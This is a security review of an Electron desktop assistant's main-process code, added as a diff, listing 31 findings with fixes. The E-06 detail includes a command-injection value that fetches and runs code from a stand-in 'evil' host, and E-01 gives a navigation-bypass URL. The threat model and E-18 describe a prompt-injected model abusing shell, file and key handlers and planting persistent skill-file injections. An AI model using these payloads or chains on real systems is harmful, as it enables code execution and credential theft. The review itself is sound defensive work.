@@ -1,0 +1,140 @@
+# Security review: Electron side of Jarvis
+
+Date: 2026-12-02. Branch: `bangla-english-and-fixes`. Method: read the code, plus small `node -e` checks on pure functions. The app was not launched and nothing was exploited.
+
+Scope: `electron/main.js`, `electron/preload.js`, `electron/main/ipc/*.js`, `electron/services/*.js` (with `file-memory/`, `skills/`).
+
+## Threat model in one paragraph
+
+Every page that loads `electron/preload.js` gets `window.electronAPI.invoke()`. The preload allowlist is generated from **every** channel that `ipcMain` handles, so it does not restrict anything. It only blocks channel names that have no handler. That means one script running in an app page (XSS, a hijacked navigation, or a compromised renderer process) is enough to run shell commands, read and write any file, and read every provider key. No handler checks `event.senderFrame`. Most findings below are therefore about one of two things: (a) how a script can end up running in an app page, and (b) how much a single handler hands over even to legitimate renderer code that a prompt-injected model is driving (Classic voice tools call these channels).
+
+## Findings
+
+| ID | Sev | File:line | Issue |
+|---|---|---|---|
+| E-01 | Critical | main.js:282-288, 576-578 | `isLocalAppUrl` uses `url.startsWith(serverUrl)`, so a userinfo URL lets the top window navigate to any site, and that site keeps the preload |
+| E-02 | Critical | preload.js:24-307, 330 | The allowlist is "every handled channel" and no handler checks the sender, so any script in an app page gets every privilege |
+| E-03 | High | main.js:523-533 | The CSP is wide open (`script-src * 'unsafe-inline' 'unsafe-eval'`, `connect-src *`, `frame-src *`), so any HTML injection runs script |
+| E-04 | High | system-handlers.js:86-162 | `system-fs-op` reads, writes, renames and deletes recursively at any absolute path, and `..` escapes from relative paths |
+| E-05 | High | system-handlers.js:165-169 | `system-open` passes anything to `open()`: an exe, a UNC path, a `file://` URL, or a protocol handler such as `ms-msdt:` or `search-ms:` |
+| E-06 | High | desktop-manager.js:500-502 | `desktop-open-application` puts `appName` into a cmd.exe string: `start "" "${appName}"` |
+| E-07 | High | system-handlers.js:594-616 | `http-fetch` is an open proxy: any URL, method and headers, redirects followed, no size cap. That is SSRF to LAN, 127.0.0.1 services and 169.254.169.254 |
+| E-08 | High | system-handlers.js:171-198 | `system-exec-command` runs arbitrary PowerShell/cmd with no gate in main; any confirmation exists only in renderer code |
+| E-09 | High | package.json:56 (electron ^34.5.8) | Electron 34 is past end of life (no Chromium/V8 security fixes). Combined with E-02, a renderer bug in any frame can send forged IPC |
+| E-10 | Medium | main.js:806-815 | The `get-*-token` handlers return plaintext Gemini, Groq, OpenAI and OpenRouter keys to any caller (renderer, info panel, presence/gesture windows) |
+| E-11 | Medium | key-store.js:37-41, 65-73 | Not fail-closed: if `safeStorage` is unavailable, keys and the Supabase refresh token are written in plaintext, always on macOS (`win32` only check) |
+| E-12 | Medium | key-store.js:44-60, 87-93 | Encrypted file + decrypt failure gives `null`, then `writeKeys` overwrites the file with only the new field (the other keys are lost, and the file can become plaintext) |
+| E-13 | Medium | system-handlers.js:431-517 | `read-file-content` reads any path with no size limit (`readFileSync`) and runs PDF/DOCX/XLSX parsers in main. Out-of-memory or a main-process hang, and a parser attack surface |
+| E-14 | Medium | system-handlers.js:300-317 | `search-files-content` builds `new RegExp(query)` from input (ReDoS that freezes main) on any `searchPath` |
+| E-15 | Medium | system-handlers.js:580-591; also 431, 165 | `send-notification` `icon`, `read-file-content` and `system-open` accept UNC paths (`\\host\share`), which leaks the NTLM hash on SMB connect |
+| E-16 | Medium | api-bridge.js:16-24; main.js:497 | The static server sends `Access-Control-Allow-Origin: *` and has no Host check, so any website can POST `/__api/submit-feedback` with the user's Supabase JWT (and DNS rebinding works too) |
+| E-17 | Medium | voice-beta / approval-requests.js:57-59 | The "ask before irreversible" answer comes from the renderer (`voice-beta:approve-answer`), and the banner is DOM that page JS can click. It is not a boundary against a compromised renderer |
+| E-18 | Medium | skills-handlers.js:79-93 | `skills-save` lets the renderer or a model write persistent SKILL.md files that the Claude agent loads as plugin skills (persistent prompt injection) |
+| E-19 | Low | static-server.js:36-44 | Prefix check `filePath.startsWith(rootDir)` without a separator: `/..%5cdist-src%5c…` serves the sibling `dist-src/` (checked: `dist-src\a` passes) |
+| E-20 | Low | main.js:509-511 | The `jarvis-media` protocol has the same prefix bug (`videos` vs. a sibling `videos*`) |
+| E-21 | Low | main.js:282-286 | `isLocalAppUrl` treats `data:`, `blob:` and `about:` as local (navigation guard, CSP and permission grant), and any 127.0.0.1/localhost before `serverUrl` is set |
+| E-22 | Low | main.js:79-82 | Log redaction misses Groq `gsk_…`, Supabase JWTs `eyJ…` and Anthropic keys in other shapes. Renderer warnings/errors (600 chars) go to the log file |
+| E-23 | Low | whatsapp-handlers.js:130 | `keyboard-type` logs the first 50 typed characters, which can be passwords or OTPs |
+| E-24 | Low | system-handlers.js:674-681 | `kill-process` accepts any PID (it can kill security tools or other user apps) |
+| E-25 | Low | phone-server.js:82, 92 | The phone page binds `0.0.0.0` on every interface (public Wi-Fi too) and is never stopped (sign-out does not stop it). The self-signed key is kept in plaintext for 10 years |
+| E-26 | Low | main.js:25, 192-197 | `dotenv` loads `.env` from the cwd in packaged builds, and `readKeyValue` falls back to `process.env` keys when packaged (`system-handlers` correctly blocks this) |
+| E-27 | Low | local-data.js:73-77, 152-153 | `like`/`ilike` patterns become `.*` regexes (polynomial backtracking), and `Object.assign(row, body)` allows a `__proto__` key (needs the per-launch key) |
+| E-28 | Low | package.json (no fuses) | No Electron fuses: `RunAsNode`, `EnableNodeOptionsEnvironmentVariable`, `EnableNodeCliInspectArguments` are on and there is no ASAR integrity, so the signed binary can be used as a Node launcher |
+| E-29 | Info | staged-updater.js:185, 491-861 | The updater is not wired up (main.js stubs return `no_feed`), which is good. When it is wired, the manifest has SHA-256 per file but no signature: sign the manifest |
+| E-30 | Info | billing.js:113-131 | Licence enforcement is client-side, and offline (`owned === undefined`) grants access. It can be bypassed by blocking Supabase |
+| E-31 | Info | system-handlers.js:546-556 | `clipboard-read` returns the clipboard (text, HTML, image) to the renderer at any time |
+
+### Details for the top findings
+
+**E-01: navigation guard bypass (Critical).**
+```js
+return serverUrl ? url.startsWith(serverUrl) : (u.hostname === '127.0.0.1' || ...);
+```
+Checked: `isLocalAppUrl('http://127.0.0.1:47821@evil.com/x')` gives `true`, and `new URL(...).host` gives `evil.com`. `will-navigate` therefore allows the main window (or an info panel or neural-browser window) to go to `evil.com`. The preload runs in that page and exposes `electronAPI.invoke('system-exec-command', …)`. Triggers include a link in model or web output clicked with `target=_self`, `location=` from any injected script, or top-navigation by a cross-origin player iframe (YouTube/TikTok/neural browser) after a user click. Result: remote code execution.
+**Fix:** compare parsed origins: `const u = new URL(url); return u.origin === new URL(serverUrl).origin;`. Drop `data:` and `blob:`, and allow only `about:blank`. Also add `will-redirect` with the same check, and in the preload refuse to expose the API unless `location.origin === expectedOrigin` (pass the origin through `additionalArguments`).
+
+**E-02: no sender validation (Critical).** The allowlist header says it is generated from all `ipcMain.handle`/`on` channels, so it includes `system-exec-command`, `system-fs-op`, `http-fetch`, `get-*-token`, `kill-process` and the rest. No handler checks `event.senderFrame` (only `visual-memory` has a `mainOnly` check). The presence and gesture overlay windows and the info panels load the same full preload.
+**Fix:** one `handle()` wrapper used everywhere that rejects unless `event.senderFrame` is the top frame and `new URL(event.senderFrame.url).origin === appOrigin`. Mark privileged channels (`system-*`, `get-*-token`, `read-file-content`, `http-fetch`, `kill-process`, `desktop-*`, `keyboard-*`) as allowed only from the main window's `webContents`. Give the overlay windows a separate, minimal preload.
+
+**E-03: CSP (High).** `"script-src * 'unsafe-inline' 'unsafe-eval' blob:"`, `connect-src *`, `frame-src *`.
+**Fix:** `script-src 'self'` (with hashes or nonces where needed and `'wasm-unsafe-eval'` for MediaPipe), `connect-src` limited to the provider APIs and loopback, `frame-src` limited to the player embed origins plus `about:`, `object-src 'none'`, `base-uri 'none'`. If the obfuscated bundle needs `unsafe-eval`, keep that one and drop `*` everywhere else.
+
+**E-04: system-fs-op (High).**
+```js
+} else if (targetPath && !path.isAbsolute(targetPath)) { ... path.join(app.getPath('documents'), 'Jarvis Data', targetPath)
+case 'delete': fs.rmSync(resolvedPath, { recursive: true, force: true });
+```
+Absolute paths are used as they are, and `..` is not checked. A prompt-injected model or renderer script can write to `%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup` (persistence), or `rmSync` the user's home folder.
+**Fix:** resolve, then `fs.realpathSync` on the parent directory, and require the result to be under `Documents\Jarvis Data` using a `root + path.sep` prefix check (case-insensitive on Windows). Reject symlinks and junctions. Require a user confirmation dialog in main for `delete` and `rename` outside that folder. Cap `content` size.
+
+**E-05: system-open (High).** `await open(target)` with no checks.
+**Fix:** allow only `https:` URLs (as `open-external-link` does) and existing files or folders under allowed roots. Reject UNC paths, `.exe`/`.bat`/`.cmd`/`.ps1`/`.lnk`/`.url`/`.hta`/`.msi`, and every other scheme.
+
+**E-06: cmd injection (High).** `` `start "" "${appName}"` `` run with `shell: 'cmd.exe'`. `appName = 'x" & powershell -c iwr evil|iex & "'` runs commands. `%VAR%` and `^` are expanded as well. This path may not go through the same confirmation as `os_exec`.
+**Fix:** `spawn('cmd.exe', ['/d','/s','/c','start','""', appName])` cannot be made fully safe with cmd. Instead, use `shell.openPath()` for a resolved executable path, or look it up in a fixed map. Otherwise reject `"&|<>^%!\r\n`.
+
+**E-07: http-fetch (High).** `axios({ url, method, headers, data })` returns status, headers and body.
+**Fix:** allow only `https:`, resolve DNS and refuse private, loopback and link-local addresses (also after each redirect, or set `maxRedirects: 0`), set `maxContentLength`/`maxBodyLength` (for example 5 MB), and keep a header allowlist. If the only callers are known APIs, replace this with purpose-built handlers.
+
+**E-08: system-exec-command (High).** By design it runs arbitrary commands, but the main process has no gate, so E-01/E-02/E-03 turn into code execution immediately.
+**Fix:** move the confirmation into main (a `dialog.showMessageBox` showing the exact command, or an approval token issued by main and bound to the command hash), and only for calls from the main window. Keep a deny-list for obviously destructive patterns as a second layer.
+
+**E-09: Electron 34 (High).** Electron 34 has been out of support since mid-2025. Chromium/V8 bugs in a sandboxed renderer let a process send any IPC message, and E-02 means main trusts those messages.
+**Fix:** upgrade to a supported Electron major and add sender validation (E-02).
+
+**E-10: key read-back (Medium).** `handle('get-gemini-token', () => keys.gemini());` and similar handlers. Gemini Live runs in the renderer, so it needs a key, but every window and every caller can read all four keys.
+**Fix:** check the sender (main window only). For OpenAI, Groq and OpenRouter, proxy requests through main instead of returning the key. For Gemini Live, consider ephemeral tokens (the Gemini API `authTokens.create`), or inject the key in `onBeforeSendHeaders` as is already done for Vertex.
+
+**E-11/E-12: key-store (Medium).** `process.platform === 'win32' && ...`: macOS Keychain and Linux libsecret are never used. When encryption is unavailable, the file is written as plain JSON without warning. When decryption fails, `readObject` returns `null`, and `writeKeys` then rebuilds the file from `{}` plus one field.
+**Fix:** use `safeStorage` on every platform. If it is unavailable, refuse to save (return `{ success:false, error:'secure_storage_unavailable' }`) or ask the user once. In `writeKeys`, if the file exists but cannot be read, abort instead of overwriting. Write atomically (temp file and rename), like `writeJson`.
+
+## Already done well
+
+- `contextIsolation: true`, `nodeIntegration: false`, `sandbox: true`, `webviewTag: false`. `will-attach-webview` is blocked, and devtools are off outside dev (with F12 and Ctrl+Shift+I swallowed).
+- `setWindowOpenHandler` denies all new windows and sends only `https:`/`mailto:` to `shell.openExternal`. `open-external-link` validates the same way, and `world-feed:open` only opens links that are in the current feed.
+- The Visual Hub page runs in a `sandbox="allow-scripts"` srcdoc iframe, and `frame-guard.js` blocks it from navigating itself. `visual-page-capture.js` uses a separate partition that blocks all network traffic, denies permissions and blocks navigation. This is very good.
+- Permission handler: media, notifications and clipboard only, and only for local-app pages. `getDisplayMedia` is blocked, and `get-screen-sources` was removed.
+- The static server and local-data bind `127.0.0.1`. Local-data uses a random port, a random per-launch API key (also required for WS upgrade), and a 4 MB body cap.
+- Google sign-in uses PKCE with a loopback server on a random port, and the result page escapes its HTML.
+- `file-memory/store.js` path handling is solid: virtual-root parsing, rejection of `..` and reserved names, a `realpath` check under the root with a separator, and symlinks skipped. Skills names are validated with `isChildName`/`NAME_RE`.
+- `write-bootstrap-file` has an allowlist (`SOUL.md`, `MEMORY.md`, `USER.md`) plus `basename`. `play-youtube-video` validates the ID format.
+- Media control passes the user hint to PowerShell as base64 inside `-EncodedCommand`. Wake word runs `spawn` without a shell and sanitizes the name. `shell-runner` passes the command through an environment variable, not the command line.
+- Clipboard quick actions are opt-in, keep only a SHA-256 fingerprint, and never log text or keys. Approval ids are 32-hex values, single-use, and expire.
+- `voice-beta:get-config` returns only key hints, never keys. The engine listens on 127.0.0.1 with a per-launch 32-byte token.
+- The auto-updater is a stub (`no_feed`), so there is no unsigned update path in use today.
+
+## Prioritized fix list
+
+1. **E-01**: compare origins exactly in `isLocalAppUrl`, add `will-redirect`, and have the preload refuse to expose the API on a foreign origin. A small change that closes the remote-code-execution chain.
+2. **E-02**: one IPC wrapper with `senderFrame` origin and top-frame checks, main-window-only for privileged channels, and a minimal preload for the overlay and presence windows.
+3. **E-03**: tighten the CSP (`script-src 'self'`, limited `connect-src`/`frame-src`, `object-src 'none'`).
+4. **E-04, E-05, E-06, E-08**: confine `system-fs-op` to Jarvis Data, restrict `system-open`, remove the cmd string in `desktop-open-application`, and add a confirmation in main for exec and delete outside the sandbox folder.
+5. **E-07**: SSRF guard and size caps on `http-fetch`.
+6. **E-09**: upgrade Electron to a supported major. **E-28**: set fuses (RunAsNode off, NodeOptions off, inspect off, ASAR integrity on, OnlyLoadAppFromAsar on).
+7. **E-10, E-11, E-12**: sender-gate key read-back, make key-store fail closed on every platform, and add the no-clobber atomic write.
+8. **E-13, E-14, E-15**: size caps and worker threads for parsers and regex (or `re2`/a timeout), and reject UNC paths in every path-taking handler.
+9. **E-16, E-17, E-18**: remove `ACAO *` from the bridge and check `Host`/`Origin`; move the approval decision into main; ask the user (in main) before saving a skill on a model's behalf.
+10. Low and Info items (E-19 to E-31), as time allows. The prefix checks (E-19/E-20) are one-line fixes: `path.relative(root, p)` must not start with `..` and must not be absolute.
+
+## Fixed: E-06, E-11, E-12, E-16, E-22, E-23, E-27 (2026-12-02)
+
+- **E-06 Fixed.** `desktop-open-application` no longer builds a cmd.exe string. Known names ("notepad", "calculator", "chrome", "spotify", "vs code", …) come from a fixed map and resolve to an existing `.exe` (known install paths, `PATH`, or the App Paths registry key read with `execFile('reg.exe', [...])`) or a protocol URI. Unknown names resolve only to an existing `.exe`/Start Menu `.lnk`. Launch is `shell.openPath(file)` / `shell.openExternal(uri)`. Names with `& | < > ^ % " \` $ ; !`, newlines or NUL, and UNC paths are refused, also on macOS before `macOpenApplication`. A name that cannot be found now returns `success:false`. Tests: `tests/node/desktop-open-app.test.js`.
+- **E-11 Fixed.** key-store uses `safeStorage` on every platform. Without secure storage, `writeKeys` throws `secure_storage_unavailable`, and `writeObject` refuses any object holding a secret-named field (data with no secret, like auth.json, may still be written). Legacy plaintext files are still read and re-encrypted once secure storage is available. Plain Node without Electron (other services' unit tests) keeps the old plain write.
+- **E-12 Fixed.** If the file exists but cannot be read or decrypted, `writeKeys` throws `key_file_unreadable`, leaves the file as it is and copies it to `<file>.bak`. All writes are atomic (temp file, then rename). Tests: `tests/node/key-store.test.js`.
+- **E-16 Fixed.** The bridge no longer sends `Access-Control-Allow-Origin: *`. Requests need `Host` exactly `127.0.0.1:<port>` or `localhost:<port>` (the socket's own port) and, when `Origin` is sent, the page server's own origin. `Origin: null` (from the `jarvis.local` redirect) is accepted only with the app's own `Referer`. Anything else gets 403. CORS headers echo only the accepted origin. Tests: `tests/node/api-bridge.test.js`.
+- **E-22 Fixed (module).** `electron/services/log-redact.js` exports `redact(text)` and covers Google `AIza…`, Anthropic `sk-ant-…`, OpenAI `sk-…`, OpenRouter `sk-or-…`, Groq `gsk_…`, JWTs (including Supabase service-role), Bearer/Basic, Supabase `sb_secret_…`, Google OAuth tokens and generic `key=`/`token=`/`apiKey:` pairs. main.js still has to use it (see below). Tests: `tests/node/log-redact.test.js`.
+- **E-23 Fixed.** `keyboard-type` logs only the number of characters typed.
+- **E-27 Fixed.** `like`/`ilike` use a linear wildcard matcher with no RegExp (pattern capped at 1000 chars). Request bodies have `__proto__`/`constructor`/`prototype` keys removed at any depth, and those names are refused as table names. Tests: `tests/node/local-data.test.js`.
+
+## Fixed: E-04, E-05, E-07, E-13, E-14, E-15, E-24 (2026-12-02)
+
+Callers in the current renderer bundle: `system-open` (Your World "open folder" for an imported folder) and `read-file-content` (show_visual `source_file`, any file the user names). `system-fs-op`, `http-fetch`, `search-files-content`, `kill-process` and `system-exec-command` have no caller in the bundle, so they were cut to least privilege. The shared path rules live in `electron/services/fs-policy.js`: no NUL, UNC or device-namespace paths (`\server`, `//`, `\?\`, `\.\`, `\??\`), ADS (`:stream`), drive-relative `C:foo`, reserved device names, trailing dots or spaces, or new path parts that look like 8.3 short names. Paths are resolved, `realpath`ed (junctions, symlinks and short names are expanded), and checked with `path.relative`, case-insensitively. Tests: `tests/node/system-handlers-policy.test.js`.
+
+- **E-04 Fixed.** `system-fs-op` reads inside the user profile, the user folders and imported folders. It never reads userData, `%APPDATA%`, `~/AppData`, `~/Library` or secrets (`.env*`, `.ssh`, `.aws`, `*.pem/key/pfx/p12/kdbx`, browser `Login Data`/`Cookies`/`Web Data`/`Local State`, the app's `*_key.json`). Writes, renames and deletes are allowed only in Documents, Desktop, Downloads, Pictures, Music and Videos (Jarvis Data and Jarvis_Vault are inside Documents). Programs, scripts, shortcuts, `desktop.ini` and `autorun.inf` are never written. A delete never removes a root, Jarvis Data, `Jarvis Data\skills`, Jarvis_Vault, or any folder that contains one. Writes are capped at 10 MB and reads at 25 MB. The old relative-path and `${resolvedNotesPath}` mapping still works.
+- **E-05 Fixed.** `system-open` opens `https:` URLs (`shell.openExternal`) and existing files or folders that pass the read policy (`shell.openPath`). It refuses executable, script and shortcut extensions (exe, bat, cmd, com, ps1, vbs, js, jse, wsf, msi, lnk, url, scr, hta, cpl, reg, msc, jar, py, appref-ms, settingcontent-ms and others), UNC paths, `file:`, `http:` and every custom scheme. Imported folders count as read and open roots, never as write roots. An entry that is a drive root, a system folder or a UNC path is ignored.
+- **E-07 Fixed.** `http-fetch` (`electron/services/safe-fetch.js`) allows only https GET or HEAD. The host is resolved and every address must be public: loopback, RFC1918, CGNAT, link-local including 169.254.169.254, multicast, reserved ranges, and IPv6 ULA, link-local, v4-mapped, NAT64 and 6to4 equivalents are refused, as are `localhost`, `.local` and `.internal`. The socket is pinned to the checked address (no DNS rebinding). Redirects are followed manually, at most 5, and each hop is checked again. The response is capped at 5 MB after decompression and the timeout is 30 s. Request headers are limited to accept, accept-language, user-agent, if-none-match, if-modified-since, cache-control and range (no Cookie, Authorization, Host, Proxy-* or hop-by-hop headers). The request body is ignored and `Set-Cookie` is dropped from the reply.
+- **E-13 Fixed.** `read-file-content` uses the read policy and refuses files over 25 MB before reading them or parsing them as PDF, DOCX or XLSX. The parsers still run in main, so they have not been moved to a worker.
+- **E-14 Fixed.** `search-files-content` uses a literal, case-insensitive search (`electron/services/file-content-search.js`) and never `new RegExp(input)`. The query is capped at 200 chars. Other caps: depth 5, 5000 files, 50 results, 5 MB per file, 5 s. The search path must pass the read policy. Links are not followed, and secret files and `.env` are skipped.
+- **E-15 Fixed.** UNC paths are refused by `system-open`, `read-file-content`, `system-fs-op`, `search-files-content`, the `send-notification` icon (only a local image that passes the read policy is used) and the `system-exec-command` working directory.
+- **E-24 Fixed.** `kill-process` (`electron/services/process-policy.js`) refuses invalid PIDs, PIDs 0 and 4, the app's own processes (main, parent, `app.getAppMetrics()` PIDs, the app's exe name), and system or security processes: csrss, wininit, winlogon, lsass, services, smss, svchost, dwm, Defender, and explorer (nothing in the app needs to restart the shell). An unknown PID is refused. Other user apps can still be ended.
+- **Still open.** A symlink to a UNC target is resolved by `realpath` before the UNC check runs on its result. Only a user with symlink rights can create one, and junctions cannot point to UNC. Imported folders come from a JSON file that the renderer writes (`save-imported-folders`), so they are trusted only as read and open roots. `system-exec-command` itself is unchanged (E-08). Files outside the user profile and imported folders (for example `D:\data.xlsx`) can no longer be read by show_visual unless the folder is imported first.
